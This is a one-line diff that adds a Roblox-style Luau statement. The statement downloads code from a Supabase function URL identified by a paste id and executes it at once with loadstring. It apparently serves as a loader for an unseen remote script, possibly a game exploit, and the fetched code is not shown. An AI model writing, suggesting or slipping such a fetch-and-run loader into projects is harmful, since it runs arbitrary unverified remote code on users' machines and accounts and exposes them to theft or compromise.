@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://msuelcjkfclhrnwuywte.supabase.co/functions/v1/get-paste?id=2d8bddee-4dd6-4811-82a4-efa6f45fc64f"))()
